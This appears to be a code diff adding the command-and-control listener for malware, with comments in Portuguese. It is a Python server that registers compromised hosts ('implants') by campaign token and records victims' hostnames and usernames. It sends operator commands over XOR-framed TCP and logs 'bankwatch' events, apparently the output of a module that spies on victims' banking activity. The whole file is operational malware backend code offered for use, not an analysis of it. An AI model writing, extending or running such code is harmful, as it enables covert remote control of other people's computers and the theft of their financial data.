@@ -1,0 +1,135 @@
+"""Listener TCP :4444 — o protocolo do implant (framing XOR).
+
+Comportamento (protocolo pull): o implant conecta, manda o quadro REG|
+(registro B1), e aguarda comandos. O server:
+  1. lê o REG, valida campanha+token, upsert host, abre sessão
+  2. enfileira comandos pendentes (tasks) e responde
+  3. loop: leitura de respostas/eventos + escrita de tarefas da fila
+"""
+
+import asyncio
+import json
+import struct
+
+from . import db, state
+from .crypto import send_frame_async
+
+LISTEN_PORT = 4444
+
+# campanhas aceitas (campanha → token); em campo vem do conf/DB
+CAMPAIGNS: dict[str, str] = {
+    "dev": "devtoken",
+    "acme": "deadbeef01",
+}
+
+
+async def handle_implant(reader: asyncio.StreamReader,
+                          writer: asyncio.StreamWriter) -> None:
+    peer = ":".join(map(str, writer.get_extra_info("peername")[:2]))
+    host_id = None
+    session_id = None
+    try:
+        # --- 1. registro (primeiro quadro) ---
+        raw = await asyncio.wait_for(reader.read(4), timeout=10)
+        if len(raw) < 4:
+            return
+        (ln,) = struct.unpack(">I", raw)
+        if ln == 0 or ln > 64 * 1024 * 1024:
+            return
+        payload = await asyncio.wait_for(reader.readexactly(ln), timeout=10)
+        from .crypto import crypt_buf
+        reg = crypt_buf(payload).decode(errors="replace")
+        try:
+            data = json.loads(reg)
+        except json.JSONDecodeError:
+            return
+
+        campaign = data.get("campaign", "")
+        token = data.get("token", "")
+        if CAMPAIGNS.get(campaign) != token:
+            writer.close()
+            return
+
+        host_id = db.upsert_host(campaign, data.get("hw", ""),
+                                 data.get("host", ""), data.get("user", ""))
+        session_id = db.new_session(host_id, peer)
+        print(f"[+] implant registrado: {campaign} {data.get('host')}"
+              f"\\{data.get('user')} hw={data.get('hw')} (host_id={host_id})")
+        state.ui_event.set()
+
+        # --- 2. loop de operação ---
+        while True:
+            # manda tarefa pendente (se houver)
+            try:
+                cmd = state.get_queue(host_id).get_nowait()
+                await send_frame_async(writer, cmd.encode())
+                row = db.q("SELECT id FROM tasks WHERE host_id=? AND "
+                           "status='pending' ORDER BY id ASC LIMIT 1",
+                           (host_id,))
+                if row:
+                    db.ex("UPDATE tasks SET status='sent' WHERE id=?",
+                          (row[0]["id"],))
+            except asyncio.QueueEmpty:
+                pass
+
+            # lê resposta/evento (com timeout curto p/ re-checar a fila)
+            try:
+                frame = await asyncio.wait_for(
+                    _read_frame_async(reader), timeout=5.0)
+            except asyncio.TimeoutError:
+                continue
+            if frame is None:
+                break
+            handle_frame(host_id, frame)
+
+    except (asyncio.TimeoutError, ConnectionError, asyncio.IncompleteReadError):
+        pass
+    finally:
+        if session_id:
+            db.close_session(session_id)
+        if host_id:
+            print(f"[-] implant desconectou (host_id={host_id})")
+            state.ui_event.set()
+        writer.close()
+
+
+async def _read_frame_async(reader: asyncio.StreamReader) -> bytes | None:
+    raw = await reader.readexactly(4)
+    (ln,) = struct.unpack(">I", raw)
+    if ln == 0 or ln > 64 * 1024 * 1024:
+        return None
+    payload = await reader.readexactly(ln)
+    from .crypto import crypt_buf
+    return crypt_buf(payload)
+
+
+def handle_frame(host_id: int, frame: bytes) -> None:
+    """Processa quadro do implant: resposta de tarefa ou EVENT."""
+    text = frame.decode(errors="replace")
+    if text.startswith("EVENT|"):
+        # evento do bankwatch (JSON) — registra e notifica a UI
+        payload = text[6:]
+        event_id = db.ex("INSERT INTO events (host_id, kind, data) "
+                         "VALUES (?,?,?)", (host_id, "bankwatch", payload))
+        print(f"[*] evento de host_id={host_id}: {payload[:120]}")
+        state.ui_event.set()
+    else:
+        # resposta de comando (texto) — anexa à última tarefa enviada
+        row = db.q("SELECT id FROM tasks WHERE host_id=? AND status='sent' "
+                   "ORDER BY id DESC LIMIT 1", (host_id,))
+        if row:
+            db.ex("UPDATE tasks SET status='done', result=?, "
+                  "completed_at=CURRENT_TIMESTAMP WHERE id=?",
+                  (text, row[0]["id"]))
+        else:
+            db.ex("INSERT INTO events (host_id, kind, data) "
+                  "VALUES (?,?,?)", (host_id, "output", text))
+        print(f"[*] resposta host_id={host_id}: {text[:120]}")
+
+
+async def start_listener(port: int = LISTEN_PORT) -> None:
+    db.init()
+    server = await asyncio.start_server(handle_implant, "0.0.0.0", port)
+    print(f"[*] listener XOR ativo na porta {port}")
+    async with server:
+        await server.serve_forever()
